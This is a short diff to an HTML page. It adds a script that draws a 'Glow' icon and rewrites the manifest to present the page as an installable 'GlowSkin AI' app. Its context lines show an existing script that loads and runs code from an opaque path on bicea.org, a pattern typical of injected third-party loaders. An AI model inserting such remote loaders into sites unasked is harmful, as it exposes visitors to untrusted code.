@@ -115,5 +115,19 @@ s.setAttribute('data-cfasync','false');
 s.src='https://bicea.org'+'/14/5d47a608c530d320046234e094c953be';
 document.body.appendChild(s);
 </script>
+<script>
+(function(){
+  var c = document.createElement('canvas');
+  c.width = 512; c.height = 512;
+  var ctx = c.getContext('2d');
+  ctx.fillStyle = '#0f4c5c'; ctx.fillRect(0,0,512,512);
+  ctx.fillStyle = '#f4a261'; ctx.beginPath(); ctx.arc(256,256,190,0,7); ctx.fill();
+  ctx.fillStyle = '#1d3557'; ctx.font = 'bold 95px sans-serif'; ctx.textAlign = 'center'; ctx.fillText('Glow',256,285);
+  var png = c.toDataURL('image/png');
+  var m = {name:"GlowSkin AI",short_name:"GlowSkin",start_url:location.href,display:"standalone",background_color:"#0f4c5c",theme_color:"#0f4c5c",icons:[{src:png,sizes:"512x512",type:"image/png"}]};
+  var l = document.querySelector('link[rel="manifest"]');
+  if(l) l.href = 'data:application/manifest+json,' + encodeURIComponent(JSON.stringify(m));
+})();
+</script>
 </body>
 </html>
